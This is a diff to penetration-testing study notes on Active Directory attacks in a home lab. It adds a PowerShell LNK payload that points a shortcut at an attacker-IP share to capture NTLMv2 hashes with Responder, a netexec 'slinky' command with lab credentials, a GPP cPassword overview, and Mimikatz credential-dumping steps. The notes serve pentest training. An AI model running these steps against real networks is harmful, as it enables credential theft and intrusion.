@@ -281,12 +281,13 @@ Hands-on:
 LNK file attacks abuse malicious Windows shortcut (`.lnk`) files to execute attacker-controlled commands or trigger payloads when a user interacts with them. Attackers can exploit shortcut execution behavior to gain code execution, capture authentication hashes, or establish an initial foothold in an Active Directory environment.
 
 Resource:
+1. LNK File attack Payload -
 ```powershell
 $objShell = New-Object -ComObject WScript.shell
 
 $lnk = $objShell.CreateShortcut("C:\test.lnk")
 
-$lnk.TargetPath = "\\192.168.138.149\@test.png"
+$lnk.TargetPath = "\\<atckr-ip>\@test.png"
 
 $lnk.WindowStyle = 1
 
@@ -298,6 +299,49 @@ $lnk.HotKey = "Ctrl+Alt+T"
 
 $lnk.Save()
 ```
-1. Additional resources for forced authentication:  
+2. Additional resources for forced authentication:  
 	[https://www.ired.team/offensive-security/initial-access/t1187-forced-authentication#execution-via-.rtf](https://www.ired.team/offensive-security/initial-access/t1187-forced-authentication#execution-via-.rtf)
+3. Automated attack using CME/NetExec:
+   `netexec smb 192.168.122.244 -d marvel.local -u fcastle -p Password1 -M slinky -o NAME=test SERVER=192.168.122.71`
+> Right now in this environment we are not having any exposed file shares.
+> We might have it in the real environment.
 
+Hands-on:
+1. `On Windows System`, Run `Powershell as Administrator` and execute the previous `LNK File Attack Payload`
+   rename the o/p file `test` by adding `~` or `@` at start so that the file appears higher as possible in the directory
+2. Put the `test` file in the file share (in reality you can put it anywhere)
+3. run : `responder -I eth0 -dPv` 
+4. Switch dir and then get back to `test` file dir
+5. Check Responder... NTLMv2 hashes are dumped
+
+# GPP / cPassword Attacks
+Group Policy Preferences (GPP) attacks exploit legacy Windows configurations where credentials were stored in Group Policy XML files using the reversible `cPassword` encryption format. Attackers with access to SYSVOL can retrieve these files and decrypt the AES-encrypted passwords using Microsoft's publicly known key, potentially exposing privileged domain credentials.
+
+**Overview:**
+- Group Policy Preferences (GPP) allowed admins to create policies using embedded credentials.
+- These credentials were encrypted and placed in a `cPassword`.    
+- The encryption key was accidentally released.    
+- Patched in MS14-025, but it doesn’t prevent exploitation of previously stored credentials.    
+- **Still relevant in penetration testing.**
+
+# Mimikatz
+**Mimikatz** is a **post-exploitation** tool used to extract plaintext credentials, NTLM hashes, and Kerberos tickets from Windows systems. It supports attacks such as **Pass-the-Hash, Pass-the-Ticket, Golden Ticket, and Silver Ticket attacks**.
+
+**Note:** Mimikatz is a high-risk tool and its execution may trigger **EDR/AV alerts, SIEM detections, or incident response investigations**. Its use can be **detected and flagged** by the defensive team.
+
+#### Credential Dumping using `mimikatz` 
+>**Tip:**
+>**File transfer from linux to windows -**
+>On Linux : `python3 -m http.server 1234`
+>On Windows : Just navigate to URL `http://<linux-ip>:1234`
+
+Hands-on:
+1. Download mimikatz from github transfer it to Windows client
+   Resource : https://github.com/gentilkiwi/mimikatz
+2. Navigate to mimikatz, run : `mimikatz.exe`
+3. Set `privilege::debug` (run `privilege::` list available options)
+4. Run: `sekurlsa::logonPasswords` 
+   Dumps Secrets
+
+> Try out more tools like `certipy`
+> **Certipy** is a powerful offensive and defensive toolkit for enumerating and abusing Active Directory Certificate Services (AD CS). It helps red teamers, penetration testers, and defenders assess AD CS misconfigurations - including full support for identifying and exploiting all known ESC1-ESC17 attack paths.
